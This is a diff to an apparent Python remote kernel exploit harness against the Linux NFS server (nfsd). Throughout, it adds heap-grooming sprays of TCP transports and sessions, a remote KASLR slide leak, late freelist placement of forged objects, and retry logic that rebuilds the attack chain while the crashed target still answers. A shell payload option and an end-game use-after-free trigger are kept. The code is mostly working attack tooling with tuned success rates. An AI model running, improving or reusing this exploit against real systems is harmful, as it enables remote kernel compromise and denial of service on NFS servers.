@@ -141,6 +141,23 @@ SHELL_CFG = os.environ.get("TF_SHELL_CFG", "/tmp/tf_shell")
 SHELL_TIMEOUT = float(os.environ.get("TF_SHELL_TIMEOUT", "20"))
 SHELL_INTERACTIVE = os.environ.get("TF_SHELL_INTERACTIVE", "0") in (
     "1", "yes", "true")
+# Pre-trigger failures (slide lottery, march miss, gate, ...) are retried with
+# a completely fresh chain: no trigger was sent, so the server state is still
+# intact and a second lottery ticket is worth more than aborting.
+RETRIES = max(1, int(os.environ.get("TF_RETRIES", "1")))
+# A trigger that produced no proof is normally fatal (the callback ran with a
+# bad sub_info and oopsed).  If the target still answers, a fresh chain can be
+# tried: the wedged transport is one xprt, nfsd's other threads keep serving.
+# TF_DEBUG_DROP_S=1 skips the S placement on purpose, to test that recovery.
+RETRY_TRIGGER = os.environ.get("TF_RETRY_TRIGGER", "0") in ("1", "yes", "true")
+DEBUG_DROP_S = os.environ.get("TF_DEBUG_DROP_S", "0") in ("1", "yes", "true")
+# TF_IMPL_NAMES=1 carries the A and S payloads in the IMPLEMENTER DOMAIN of a
+# fresh client (short 8-byte owner name -> kmalloc-8) instead of a 64-byte
+# cl_name: the only kmalloc-64 allocation of the request is then the verbatim
+# 64-byte domain, the same path that places T reliably (10/10 remote runs on
+# 2026-11-29 vs 5/6 with cl_names).
+IMPL_NAMES = os.environ.get("TF_IMPL_NAMES", "1") in ("1", "yes", "true")
+TRIGGERED = False
 NAME_BUDGET = int(os.environ.get("TF_NAME_BUDGET", "64"))
 STRICT_MARCH = os.environ.get("TF_MARCH_STRICT", "1") in ("1", "yes", "true")
 MARCH_BUDGET = int(os.environ.get("TF_MARCH_BUDGET", "256"))
@@ -618,8 +635,352 @@ def kfree_via_forge(ch, sid, w, t, addr, label="kfree"):
 
 
 # -------------------------------------------------------------------- victim
+S1_ANCHORS = [int(x, 0) for x in os.environ.get(
+    "TF_ANCHORS", "0xF60,0xF00,0x6C0,0xDE0").split(",") if x.strip()]
+
+
+def _s1_pre_conns(ch, n):
+    """S1: connect n TCP transports BEFORE the victim's CREATE_SESSION so the
+    socket/skb pages are allocated first (buddy LIFO adjacency).  Returns the
+    transports; they are bound to the victim session later."""
+    out = []
+    cap = Z.conn_cap(ch.p.nfsd_threads, ch.p.temp_conn_cap)
+    for _ in range(int(n)):
+        if getattr(ch, "temp_conns", 0) >= cap:
+            break
+        try:
+            c = Z.Transport(ch.p.host, ch.p.port, ch.stats, "s1pre")
+            ch.temp_conns += 1
+            out.append(c)
+        except Exception:                                    # noqa: BLE001
+            break
+    return out
+
+
+def _s1_bind_existing(ch, socks, sid):
+    """BIND_CONN_TO_SESSION on already-connected transports -> kmalloc-64
+    nfsd4_conn, with no new socket allocation."""
+    kept = []
+    for c in socks:
+        try:
+            st, body, _f = c.call(
+                Z.compound(b"", [Z.p32(Z.OP_BIND_CONN) + sid + Z.p32(1)
+                                 + Z.p32(0)]), label="bind_conn")
+            ops = Z.walk(body)[1]
+        except Exception:                                    # noqa: BLE001
+            try:
+                c.close()
+            except Exception:                                # noqa: BLE001
+                pass
+            ch.temp_conns -= 1
+            continue
+        if st == Z.E_OK and ops and not ops[0][1]:
+            kept.append(c)
+            ch.socks.append(c)
+        else:
+            c.close()
+            ch.temp_conns -= 1
+    return len(kept)
+
+
+def _s1_grow(ch, n):
+    """Grow the unbound transport spray (KEEPING the sockets open): the filp
+    cache then needs a fresh slab page, and the free page at the buddy head
+    right after the victim's slot page is page+1 (measured trace)."""
+    fl = _s1_pre_conns(ch, n)
+    for c in fl:
+        ch.socks.append(c)
+    return len(fl)
+
+
+def s1_quick_vote(ch, sid, offmap, label="r"):
+    """Replay ONLY the top pair (0xF00 -> 0xF60) and vote: one RPC, no
+    re-arm when the armed state already holds."""
+    idx_of = {o: i for i, o in offmap.items()}
+    w, t = idx_of.get(0xF00), idx_of.get(0xF60)
+    if w is None or t is None:
+        return None, {}
+    try:
+        if ch.armed is None or ch.armed.get("t") != t:
+            ch.arm_candidate(sid, w)
+        blob, _full = replay_window(ch, sid, t, label="s1q_%s" % label)
+    except (Z.Abort, C2.Refuse) as exc:
+        rec("slide_window", anchor="0xf60", round=label, accept=False,
+            why=str(exc)[:120])
+        return None, {}
+    sl, info = vote_window(blob, ch)
+    rec("slide_window", anchor="0xf60", page1_bytes=0x89, round=label,
+        accept=(sl is not None), slide=None if sl is None else hx(sl),
+        hits=info.get("best_hits"), second=info.get("second"),
+        words=info.get("n_words"), reason=info.get("reason"))
+    ch.armed = dict(sid=sid, w=w, t=t, seqid=Z.MARKSEQ,
+                    status=Z.E_REPLAY_CACHE)
+    return sl, info
+
+
+def _s1_shake(ch, n):
+    """Open+close n transports: recycles order-0 pages around the victim's
+    slot page so its page+1 can be re-filled with fresh (stale) content."""
+    cs = []
+    for _ in range(int(n)):
+        try:
+            cs.append(Z.Transport(ch.p.host, ch.p.port, ch.stats, "s1shk"))
+        except Exception:                                    # noqa: BLE001
+            break
+    for c in cs:
+        try:
+            c.close()
+        except Exception:                                    # noqa: BLE001
+            pass
+    return len(cs)
+
+
+_S1_PREV = {}
+
+
+S1_KC_EVERY = int(os.environ.get("TF_KC_VICTIM_EVERY", "1"))
+
+
+def s1_kc_victim(ch, sid, k):
+    """S1 instrument: the victim's slot page, its page+1 class, and whether
+    either rotated since the previous victim.  Never feeds a decision.
+    TF_KC_VICTIM_EVERY=n instruments every n-th victim (a session scan costs
+    ~40 s of kcore reads)."""
+    if not KCX.on or (S1_KC_EVERY > 1 and k % S1_KC_EVERY):
+        return None
+    sl = KCX.sess(sid)
+    if not sl:
+        rec("kc_slide_victim", k=k, why="session not found")
+        return None
+    slots = [KCX.q(sl + 176 + 8 * q) for q in range(SLOTS)]
+    page = slots[0] & ~0xFFF
+    pg = KCX.page(page) or {}
+    p1 = page + 0x1000
+    try:
+        mem = KCX.read(p1, 0x1000)
+    except ValueError:
+        rec("kc_slide_victim", k=k, slot_page=hx(page), why="page+1 unmapped")
+        return None
+    lo, hi = 0xFFFFFFFF80000000, 0xFFFFFFFFC0000000
+    words = [struct.unpack_from("<Q", mem, i)[0] for i in range(0, 0xFF8, 8)]
+    n_txt = sum(1 for w in words if lo <= w < hi)
+    nconn = 0
+    for o in range(0, 0x1000 - CN + 1, CN):
+        if C2.is_conn(mem, o):
+            nconn += 1
+    im = KCX.page(p1) or {}
+    sig = sum(1 for b in mem if b)
+    prev = _S1_PREV.get("page")
+    d = dict(k=k, slot_page=hx(page), page1=hx(p1),
+             slot_inuse=pg.get("inuse"), slot_objects=pg.get("objects"),
+             p1_inuse=im.get("inuse"), p1_objects=im.get("objects"),
+             text_words=n_txt, conns=nconn, nonzero=sig,
+             p1_q0=[hx(q) for q in words[:6]],
+             same_slot_page=(page == prev),
+             same_p1=(sig == _S1_PREV.get("sig")))
+    # raw text words help name the page without a decision
+    d["txt"] = [hx(w) for w in words if lo <= w < hi][:6]
+    rec("kc_slide_victim", **d)
+    _S1_PREV.update(page=page, sig=sig)
+    return d
+
+
+S1_TRACE = os.environ.get("TF_KC_TRACE", "0") in ("1", "yes", "true")
+
+
+def s1_p1(ch, page, label, extra=None):
+    """One page+1 census row (instrument only)."""
+    p1 = page + 0x1000
+    try:
+        mem = KCX.read(p1, 0x1000)
+    except ValueError:
+        rec("kc_trace", step=label, slot_page=hx(page), why="unmapped")
+        return
+    lo, hi = 0xFFFFFFFF80000000, 0xFFFFFFFFC0000000
+    words = [struct.unpack_from("<Q", mem, i)[0] for i in range(0, 0xFF8, 8)]
+    n_txt = sum(1 for w in words if lo <= w < hi)
+    im = KCX.page(p1) or {}
+    hdr = KCX.read(VMEMMAP + ((p1 - PAGE_OFF) >> 12) * 64, 64)
+    flags = struct.unpack_from("<Q", hdr, 0)[0]
+    mapping = struct.unpack_from("<Q", hdr, 0x18)[0]
+    rc = struct.unpack_from("<I", hdr, 0x34)[0]
+    d = dict(step=label, slot_page=hx(page), page1=hx(p1),
+             p1_inuse=im.get("inuse"), p1_objects=im.get("objects"),
+             flags=hx(flags), mapping=hx(mapping), refcount=rc,
+             nonzero=sum(1 for b in mem if b), text_words=n_txt,
+             txt=[hx(w) for w in words if lo <= w < hi][:6],
+             p1_head=mem[:32].hex())
+    if extra:
+        d.update(extra)
+    rec("kc_trace", **d)
+
+
+def s1_trace_steps(ch, sid):
+    """Which allocation (if any) puts a page in the victim's page+1?"""
+    sl = KCX.sess(sid)
+    if not sl:
+        rec("kc_trace", step="sess", why="not found")
+        return
+    page = KCX.q(sl + 176) & ~0xFFF
+    s1_p1(ch, page, "created")
+    opened = []
+    for target in (1, 2, 4, 8, 16, 32, 48):
+        while len(opened) < target:
+            try:
+                opened.append(Z.Transport(ch.p.host, ch.p.port, ch.stats,
+                                          "s1trc"))
+            except Exception:                                # noqa: BLE001
+                break
+        s1_p1(ch, page, "open%d" % len(opened))
+    bound = 0
+    for i, c in enumerate(opened):
+        try:
+            st, body, _f = c.call(
+                Z.compound(b"", [Z.p32(Z.OP_BIND_CONN) + sid + Z.p32(1)
+                                 + Z.p32(0)]), label="bind_conn")
+            ops = Z.walk(body)[1]
+            if st == Z.E_OK and ops and not ops[0][1]:
+                bound += 1
+        except Exception:                                    # noqa: BLE001
+            break
+        if bound in (1, 8, 42, 48):
+            s1_p1(ch, page, "bind%d" % bound)
+    s1_p1(ch, page, "bound%d" % bound)
+    ok = ch.prime_null(sid, SLOTS)
+    s1_p1(ch, page, "prime_null%d" % ok)
+    for d in range(2):
+        try:
+            ch.cn.create_session(ch.p.maxresp_cached, SLOTS, "s1dm%02d" % d)
+        except Exception:                                    # noqa: BLE001
+            break
+    s1_p1(ch, page, "dummy2")
+    more = []
+    for _ in range(48):
+        try:
+            more.append(Z.Transport(ch.p.host, ch.p.port, ch.stats, "s1tr2"))
+        except Exception:                                    # noqa: BLE001
+            break
+    s1_p1(ch, page, "open_more%d" % len(more))
+    for c in more:
+        try:
+            c.close()
+        except Exception:                                    # noqa: BLE001
+            pass
+    s1_p1(ch, page, "closed_more")
+    for c in opened:
+        try:
+            c.close()
+        except Exception:                                    # noqa: BLE001
+            pass
+    s1_p1(ch, page, "closed_all")
+
+
+def s1_one_victim(ch, k, cfg):
+    """One slide victim with the S1 groom knobs.  Returns (slide|None, info)."""
+    base_socks = len(ch.socks)
+    fill0 = _s1_pre_conns(ch, cfg["filler_before"]) if cfg["filler_before"] \
+        else []
+    pre = _s1_pre_conns(ch, cfg["pre"]) if cfg["pre"] else []
+    try:
+        sid, cached, reqs = ch.new_slot_session(ch.p.maxresp_cached, SLOTS,
+                                                "slide%02d" % k)
+        if S1_TRACE and k == 0:
+            s1_trace_steps(ch, sid)
+        made = 0
+        if pre:
+            made += _s1_bind_existing(ch, pre, sid)
+        if cfg["nconn"]:
+            made += ch.bind_conns(sid, cfg["nconn"])
+        # unbound transports: each is a struct file + sock + skb; enough of
+        # them drain the filp partial list so a FRESH filp slab page is taken
+        # from the buddy -- and the buddy head right after the victim's slot
+        # page allocation is that page's sibling (page+1).  Measured: the
+        # 33rd..48th open is where page+1 turns 0x00.. -> 12 text words.
+        filln = 0
+        for _c in fill0:
+            ch.socks.append(_c)
+            filln += 1
+        if cfg["filler"]:
+            fl = _s1_pre_conns(ch, cfg["filler"])
+            for _c in fl:
+                ch.socks.append(_c)
+            filln += len(fl)
+            rec("s1_filler", k=k, made=len(fl), total=filln)
+        ch.prime_null(sid, SLOTS)
+        succ = {i: None for i in range(SLOTS)}
+        ch.succm[sid] = succ
+        ch.pairs[sid] = []
+        found = ch.discover(sid, SLOTS, succ)
+        off, _blob, info = wire_map(ch, sid, SLOTS)
+        if off is None:
+            rec("slide_victim", k=k, sid=sid.hex(), conns=made, pairs=found,
+                why="no wire map: %s" % info)
+            return None, {}
+        ch.map_offsets(sid, off)
+        kcd = s1_kc_victim(ch, sid, k)
+        sl, sv = vote_windows(ch, sid, off)
+        r = 0
+        # HAZARD (measured 2026-11-29): re-arming the SAME anchor after the
+        # first window is fatal.  arm_candidate stores on w=0xF00, but that
+        # slot already carries the 42-byte arm tag in cr_group_info
+        # (GROUP_INFO=0xfffffe0000000008) from the 0xF60 arm, so the store's
+        # free_svc_cred() -> put_group_info(GROUP_INFO) pfaults in
+        # cpu_entry_area and kills the nfsd thread (CR2=0xfffffe0000000008).
+        # One full-page (0xF60) sample per victim is all we get: re-sampling
+        # means a NEW victim session (the k loop), not a re-arm.
+        while sl is None and cfg["quick"] and r < cfg["rounds"] - 1:
+            r += 1
+            if cfg["grow"]:
+                sh = _s1_grow(ch, cfg["grow"])
+            else:
+                sh = _s1_shake(ch, cfg["shake"])
+            sl, sv2 = s1_quick_vote(ch, sid, off, "r%d" % r)
+            rec("slide_round", k=k, round=r, grew=sh,
+                accept=(sl is not None),
+                words=sv2.get("n_words"), hits=sv2.get("best_hits"),
+                reason=sv2.get("reason"))
+            if sl is not None:
+                sv = sv2
+        rec("slide_victim", k=k, sid=sid.hex(), conns=made, pairs=found,
+            mapped=len(off), rounds=r + 1, kc_p1=(None if not kcd else dict(
+                text_words=kcd["text_words"], conns=kcd["conns"],
+                p1_inuse=kcd["p1_inuse"], same_p1=kcd["same_p1"])),
+            slide=None if sl is None else hx(sl), info=sv)
+        if sl is not None:
+            log("[S] remote slide %#x from victim %d (%d conns, %d round(s))"
+                % (sl, k, made, r + 1))
+        return sl, sv
+    except (Z.Abort, C2.Refuse, C2.ListBug, OSError) as exc:
+        rec("slide_victim", k=k, why=str(exc)[:200])
+        return None, {}
+    finally:
+        if not cfg["keep"]:
+            try:
+                ch.drop_groom(base_socks)
+            except Exception:                                # noqa: BLE001
+                pass
+
+
+def _s1_cfg():
+    return dict(
+        warm=int(os.environ.get("TF_WARM", "48")),
+        warm_prime=os.environ.get("TF_WARM_PRIME", "0") in ("1", "yes", "true"),
+        nconn=int(os.environ.get("TF_NCONN", "48")),
+        pre=int(os.environ.get("TF_PRE", "48")),
+        keep=os.environ.get("TF_KEEP", "0") in ("1", "yes", "true"),
+        dummy=int(os.environ.get("TF_DUMMY", "0")),
+        filler=int(os.environ.get("TF_FILLER", "96")),
+        filler_before=int(os.environ.get("TF_FILLER_BEFORE", "0")),
+        warmup=int(os.environ.get("TF_WARMUP", "1")),
+        rounds=int(os.environ.get("TF_ROUNDS", "1")),
+        shake=int(os.environ.get("TF_SHAKE", "0")),
+        grow=int(os.environ.get("TF_GROW", "0")),
+        quick=os.environ.get("TF_QUICK", "0") in ("1", "yes", "true"),
+        all=os.environ.get("TF_SLIDE_ALL", "0") in ("1", "yes", "true"))
+
+
 def remote_slide(ch, maxv):
-    """TF-A's remote KASLR slide, ported to this harness.
+    """TF-A's remote KASLR slide, ported to this harness (S1 knobs added).
 
     The end-game victim is primed with 14-gid AUTH_UNIX creds (the triplet),
     and its page+1 carries no text pointers (measured i31/i32: 0 words).  TF-A
@@ -627,47 +988,51 @@ def remote_slide(ch, maxv):
     a 42-slot session with a conn spray RIGHT AFTER CREATE_SESSION, prime_null
     (AUTH_NULL -> no group_info), then the OOB window votes r3x3.  The slide is
     global, so it is acquired here on dedicated victims and the end-game chain
-    reuses it.  Nothing in this function touches kcore."""
-    warm = int(os.environ.get("TF_WARM", "48"))
-    nconn = int(os.environ.get("TF_NCONN", "48"))
-    t0 = time.time()
-    for k in range(warm):
-        ch.cn.create_session(ch.p.maxresp_cached, SLOTS, "warm%02d" % k)
-    rec("slide_warm", sessions=warm, seconds=round(time.time() - t0, 2))
-    for k in range(maxv):
-        try:
-            base_socks = len(ch.socks)
-            sid, cached, reqs = ch.new_slot_session(ch.p.maxresp_cached, SLOTS,
-                                                   "slide%02d" % k)
-            made = ch.bind_conns(sid, nconn)
-            ch.prime_null(sid, SLOTS)
-            succ = {i: None for i in range(SLOTS)}
-            ch.succm[sid] = succ
-            ch.pairs[sid] = []
-            found = ch.discover(sid, SLOTS, succ)
-            off, _blob, info = wire_map(ch, sid, SLOTS)
-            if off is None:
-                rec("slide_victim", k=k, sid=sid.hex(), conns=made,
-                    pairs=found, why="no wire map: %s" % info)
-            else:
-                ch.map_offsets(sid, off)
-                sl, sv = vote_windows(ch, sid, off)
-                rec("slide_victim", k=k, sid=sid.hex(), conns=made,
-                    pairs=found, mapped=len(off), slide=None if sl is None
-                    else hx(sl), info=sv)
-                if sl is not None:
-                    log("[S] remote slide %#x from victim %d (%d conns)"
-                        % (sl, k, made))
-                    return sl, sv
-        except (Z.Abort, C2.Refuse, C2.ListBug, OSError) as exc:
-            rec("slide_victim", k=k, why=str(exc)[:200])
-        finally:
-            try:
-                ch.drop_groom(base_socks)
-            except Exception:                                    # noqa: BLE001
-                pass
-    return None, {}
+    reuses it.  Nothing in this function touches kcore.
 
+    Defaults are the measured winning groom (2026-11-29 task force, 54% ->
+    84% per-victim acceptance): TF_PRE=48 transports connected BEFORE
+    CREATE_SESSION (bound after), TF_FILLER=96 unbound transports kept open
+    after the binds, TF_WARMUP=1 throwaway cycle.  TF_PRE=0 TF_FILLER=0
+    TF_WARMUP=0 restores the historical behaviour.  Other knobs:
+    TF_WARM_PRIME=1 primes the warm sessions (drains kmalloc-64), TF_KEEP=1
+    keeps a failed victim's sockets alive, TF_DUMMY=n 42-slot sessions kept
+    between victims, TF_ROUNDS/TF_SHAKE = shake-and-re-replay rounds inside
+    one victim."""
+    cfg = _s1_cfg()
+    t0 = time.time()
+    for k in range(cfg["warm"]):
+        try:
+            wsid, _c, _r = ch.cn.create_session(ch.p.maxresp_cached, SLOTS,
+                                               "warm%02d" % k)
+            if cfg["warm_prime"]:
+                ident = ch.new_ident("sw%03d" % k)
+                ch.idents.append(ident)
+                ch.prime_victim(wsid, SLOTS, ident)
+        except Exception:                                    # noqa: BLE001
+            break
+    rec("slide_warm", sessions=cfg["warm"], prime=cfg["warm_prime"],
+        seconds=round(time.time() - t0, 2))
+    # measured: victims 0-1 accept 2/10 while k>=2 accepts ~7/10, i.e. the
+    # first groom cycle lands on a cold filp cache.  One throwaway cycle makes
+    # the first counted victim behave like the steady state.
+    for u in range(cfg["warmup"]):
+        slu, _svu = s1_one_victim(ch, -1 - u, cfg)
+        rec("slide_warmup", u=u, accept=(slu is not None))
+        if slu is not None and not cfg["all"]:
+            return slu, _svu
+    for k in range(maxv):
+        if k and cfg["dummy"]:
+            for d in range(cfg["dummy"]):
+                try:
+                    ch.cn.create_session(ch.p.maxresp_cached, SLOTS,
+                                         "dummy%02d" % d)
+                except Exception:                            # noqa: BLE001
+                    break
+        sl, sv = s1_one_victim(ch, k, cfg)
+        if sl is not None and not cfg["all"]:
+            return sl, sv
+    return None, {}
 
 def build_victim(ch, args, index=0):
     if index == 0 and not getattr(ch, "_tf2_filled", False):
@@ -1468,7 +1833,20 @@ def build_vehicle_verified(ch, tag, principals):
             # ours before anything is forged into it (inuse == 42, all 42
             # slots on the 0x60 grid of one page, every cred free-path safe).
             kc_vehicle_audit(ch, veh, principals[0] if principals else None)
-        vehicle_forge(ch, veh, vp, principals)
+        # S2: a forged store can be refused (10063/10076/11002 when a stray
+        # store/allocation moved the slot seqid between disarm and forge:
+        # measured "vB_0: forge store -> 10063/SEQ_MISORDERED" aborting a run
+        # before the trigger).  Leak that vehicle like a parked one and build a
+        # fresh one instead of aborting.
+        try:
+            vehicle_forge(ch, veh, vp, principals)
+        except (Z.Abort, C2.Refuse) as exc:
+            last = exc
+            rec("vehicle_reject", tag=tag, k=k,
+                why="forge: %s" % str(exc)[:200])
+            ch.armed_log = [x for x in ch.armed_log
+                            if not (x["sid"] == veh["sid"])]
+            continue
         bad = vehicle_verify(ch, veh, vp, fatal=False)
         if bad:
             # PARK: never DESTROY (put_group_info on an armed/forged page is a
@@ -1855,8 +2233,14 @@ def run_endgame(ch, args):
     # ---- (d) the two vehicles, built AFTER the target, before any free ----
     # v1 frees A+0x80, A+0x40, A (head P) in ONE DESTROY; v2 frees the live
     # conn at P again (head P) so the three names can take P, P+0x40, P+0x80.
+    # S2: free P+0x40 LATE, in its own vehicle, immediately before the
+    # name_S allocation; the window in which P+0x40 sits at the freelist head
+    # then shrinks to one DESTROY + one EXCHANGE_ID (TF_S2_LATE_S=0 restores
+    # the historical vB=(P+0x40, P) order).
+    LATE_S = os.environ.get("TF_S2_LATE_S", "1") in ("1", "yes", "true")
     vA = build_vehicle_verified(ch, "vA", [P + 0x80])
-    vB = build_vehicle_verified(ch, "vB", [P + 0x40, P])
+    vB = build_vehicle_verified(ch, "vB", [P] if LATE_S else [P + 0x40, P])
+    vS = build_vehicle_verified(ch, "vS", [P + 0x40]) if LATE_S else None
     vC = build_vehicle_verified(ch, "vC", [P])
     vD = build_vehicle_verified(ch, "vD", [P + 0x80])
 
@@ -1935,11 +2319,21 @@ def run_endgame(ch, args):
 
     # ---- 5. name_S takes P+0x40 (freelist head after alloc_conn took P) --
     def take(idx, nm, lab):
-        stx, ost = xid(NM[idx], nm, label="name_" + lab)
+        if IMPL_NAMES and lab in ("A", "S"):
+            stx, ost = xid_impl(NM[idx], nm, label="name_" + lab)
+        else:
+            stx, ost = xid(NM[idx], nm, label="name_" + lab)
         rec("reclaim", label=lab, rpc=stx, status=ost, name=nm.hex())
         Z.need(ost in (0, None), "EXCHANGE_ID %s -> %s", lab, ost)
 
-    take(1, name_S, "S")
+    if vS is not None:
+        frS = destroy_vehicle(ch, vS, (P + 0x40,), "vS")
+        stage("free_S_by_destroy", (not frS) or all(f for _a, f in frS),
+              freed=[[hx(a), f] for a, f in frS])
+    if DEBUG_DROP_S:
+        log("[X] TF_DEBUG_DROP_S: S chunk deliberately not placed")
+    else:
+        take(1, name_S, "S")
 
     # ---- 6. free the live conn at P (ONE DESTROY, no alloc_conn) --------
     fr2 = destroy_vehicle(ch, vC, (P,), "vC")
@@ -1981,6 +2375,8 @@ def run_endgame(ch, args):
         return 0
     ls = shell_arm()[0] if PAYLOAD == "shell" else None
     log("[T] closing socket X (XPT_CLOSE -> svc_delete_xprt -> call_xpt_users)")
+    global TRIGGERED
+    TRIGGERED = True
     X.close()
     t_trig = time.time()
     proof = None
@@ -2092,18 +2488,56 @@ def run_march(ch, args):
     return 1
 
 
-def main():
-    log("[*] tf2_endgame2 host=%s:%d mode=%s kc=%s boot=%s jsonl=%s"
-        % (HOST, PORT, MODE, KCX.on, BOOT_ID, JSONL))
+def run_slideonly(ch):
+    """S1 measurement mode: p0 + fill + N slide victims, never stop on accept.
+    Records the per-victim result and a Wilson interval for the accept rate.
+    Remote-only when TF_KC=0; TF_KC=1 annotates truth (instrument only)."""
+    cfg = _s1_cfg()
+    ch.p0()
+    if not getattr(ch, "_tf2_filled", False):
+        ch.fill96(why="before the S1 slide-rate victims")
+        ch._tf2_filled = True
+    n = int(os.environ.get("TF_SLIDE_N", "24"))
+    t0 = time.time()
+    for u in range(cfg["warmup"]):
+        slu, _svu = s1_one_victim(ch, -1 - u, cfg)
+        rec("slide_warmup", u=u, accept=(slu is not None))
+    acc = 0
+    rows = []
+    for k in range(n):
+        if k and cfg["dummy"]:
+            for d in range(cfg["dummy"]):
+                try:
+                    ch.cn.create_session(ch.p.maxresp_cached, SLOTS,
+                                         "dummy%02d" % d)
+                except Exception:                            # noqa: BLE001
+                    break
+        sl, sv = s1_one_victim(ch, k, cfg)
+        ok = sl is not None
+        acc += 1 if ok else 0
+        truth = _slide_truth()
+        rows.append(dict(k=k, accept=ok,
+                         exact=(None if (sl is None or truth is None)
+                                else sl == truth)))
+        rec("slide_rate", k=k, accept=ok, slide=None if sl is None else hx(sl),
+            truth=hx(truth), t=round(time.time() - t0, 2))
+    ph = (acc + 0.0) / n if n else 0.0
+    rec("slide_rate_sum", n=n, accept=acc, rate=round(ph, 4),
+        seconds=round(time.time() - t0, 2),
+        cfg={kk: vv for kk, vv in cfg.items()},
+        false=sum(1 for r in rows if r["exact"] is False))
+    log("[S1] slide rate %d/%d = %.1f%% in %.1fs (cfg %s)"
+        % (acc, n, 100 * ph, time.time() - t0,
+           {kk: vv for kk, vv in cfg.items() if vv}))
+    return 0
+
+
+def _new_chain():
     p = Z.make_params(HOST, PORT, victim_slots=SLOTS, vehicle_slots=SLOTS,
                       nfsd_threads=256, temp_conn_cap=20,
                       maxresp_cached=Z.MAXRESP_CACHED, min_pairs=8,
                       discovery_marks=DISC_MARKS)
     ch = TF2Chain(p, log=log, fill=FILL, sacrifice=SAC, guard=GUARD)
-    rec("env", host=HOST, port=PORT, mode=MODE, kc=KCX.on, fill=FILL,
-        guard=GUARD, sac=SAC, anchor=hx(ANCHOR), cmd=CMD, proof=PROOF,
-        page_offset_base=hx(PAGE_OFF), vmemmap_base=hx(VMEMMAP),
-        text=hx(SYMS.get("_text")), slide_truth=hx(_slide_truth()))
     install_mark_cred(ch)
     for _sock in (getattr(ch.cn, "t", None),):
         if _sock is not None:
@@ -2111,24 +2545,83 @@ def main():
                 _sock.s.settimeout(RPC_TIMEOUT)
             except OSError:
                 pass
-    rc = 9
+    return ch
+
+
+def _target_alive(timeout=3.0):
+    import socket as _sock
     try:
-        if MODE in ("march", "probe"):
-            rc = run_march(ch, None)
-        elif MODE == "bigwin":
-            rc = run_bigwin(ch, None)
-        else:
-            rc = run_endgame(ch, None)
-    except Exception as exc:                                # noqa: BLE001
-        import traceback
-        traceback.print_exc()
-        rec("abort", error=repr(exc))
-        rc = 1
-    finally:
-        rec("done", rc=rc, rpc=ch.stats, marks=ch.marks, arms=ch.arms,
-            probes=ch.probes, stages=STAGES, strict_march=STRICT_MARCH,
-            march_budget=MARCH_BUDGET)
-    return rc
+        _c = _sock.create_connection((HOST, PORT), timeout=timeout)
+        _c.close()
+        return True
+    except OSError:
+        return False
+
+
+def _drop_chain(ch):
+    """Close every socket of a chain that never reached the trigger."""
+    for s in list(getattr(ch, "socks", [])) + list(getattr(ch, "nm", [])):
+        try:
+            s.close()
+        except Exception:                                    # noqa: BLE001
+            pass
+
+
+def main():
+    global TRIGGERED
+    log("[*] tf2_endgame2 host=%s:%d mode=%s kc=%s boot=%s jsonl=%s retries=%d"
+        % (HOST, PORT, MODE, KCX.on, BOOT_ID, JSONL, RETRIES))
+    last_rc, ch = 9, None
+    for attempt in range(RETRIES):
+        ch = _new_chain()
+        rec("env", host=HOST, port=PORT, mode=MODE, kc=KCX.on, fill=FILL,
+            guard=GUARD, sac=SAC, anchor=hx(ANCHOR), cmd=CMD, proof=PROOF,
+            attempt=attempt, retries=RETRIES,
+            page_offset_base=hx(PAGE_OFF), vmemmap_base=hx(VMEMMAP),
+            text=hx(SYMS.get("_text")), slide_truth=hx(_slide_truth()))
+        rc = 9
+        try:
+            if MODE == "slideonly":
+                rc = run_slideonly(ch)
+            elif MODE in ("march", "probe"):
+                rc = run_march(ch, None)
+            elif MODE == "bigwin":
+                rc = run_bigwin(ch, None)
+            else:
+                rc = run_endgame(ch, None)
+        except Exception as exc:                            # noqa: BLE001
+            import traceback
+            traceback.print_exc()
+            rec("abort", attempt=attempt, error=repr(exc))
+            rc = 1
+        finally:
+            last_rc = rc
+            rec("attempt", attempt=attempt, rc=rc, triggered=TRIGGERED,
+                stages=STAGES, marks=ch.marks, arms=ch.arms, probes=ch.probes)
+            if not TRIGGERED:
+                _drop_chain(ch)
+            STAGES[:] = []
+        retry = rc != 0 and attempt + 1 < RETRIES
+        if rc == 0:
+            break
+        if TRIGGERED:
+            if not (retry and RETRY_TRIGGER):
+                break
+            if not _target_alive():
+                log("[retry] trigger produced no proof and the target no "
+                    "longer answers: stopping")
+                break
+            log("[retry] trigger produced no proof but the target answers: "
+                "rebuilding the chain (attempt %d/%d)"
+                % (attempt + 2, RETRIES))
+            TRIGGERED = False
+            continue
+        log("[retry] attempt %d/%d failed (rc=%d, no trigger sent): "
+            "rebuilding the chain" % (attempt + 1, RETRIES, rc))
+    rec("done", rc=last_rc, rpc=ch.stats, marks=ch.marks, arms=ch.arms,
+        probes=ch.probes, stages=STAGES, strict_march=STRICT_MARCH,
+        march_budget=MARCH_BUDGET, attempts=RETRIES, triggered=TRIGGERED)
+    return last_rc
 
 
 if __name__ == "__main__":
